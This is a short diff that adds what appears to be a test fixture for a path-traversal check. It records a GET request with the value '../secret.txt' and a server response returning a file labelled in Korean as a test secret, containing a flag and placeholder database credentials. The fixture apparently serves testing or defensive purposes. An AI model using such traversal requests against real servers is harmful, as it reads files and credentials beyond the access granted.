@@ -1,0 +1,13 @@
+> GET /files?name=../secret.txt
+
+HTTP/1.1 200 OK
+Server: hp-server
+Content-Type: text/plain; charset=utf-8
+Content-Length: 141
+Connection: keep-alive
+
+# TEST SECRET - 실제 비밀 아님 (검증용 마커: REAL_SECRET)
+FLAG=REAL_SECRET{7f3a9c2e}
+db_user=root
+db_password=REAL_SECRET_db_pass
+
